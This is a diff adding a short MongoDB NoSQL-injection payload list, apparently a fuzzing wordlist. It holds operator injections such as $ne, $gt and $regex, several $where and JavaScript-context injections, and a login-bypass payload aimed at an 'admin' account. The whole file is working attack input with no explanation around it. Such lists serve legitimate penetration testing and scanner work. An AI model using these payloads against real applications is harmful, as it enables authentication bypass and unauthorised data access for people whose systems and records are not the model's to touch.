@@ -1,0 +1,15 @@
+# NoSQL Injection payloads - MongoDB
+{"$gt": ""}
+{"$ne": null}
+{"$regex": ".*"}
+{"$where": "1==1"}
+{"$gt": 0}
+{"$exists": true}
+'; return 1; //
+'; return '' == '
+1; return true
+{"$or": [{"username": {"$gt": ""}}, {"username": {"$lt": "zzz"}}]}
+{"username": {"$regex": "^admin"}, "password": {"$ne": ""}}
+{"$comment": "test"}
+true; return true
+false, $where: '1 == 1'
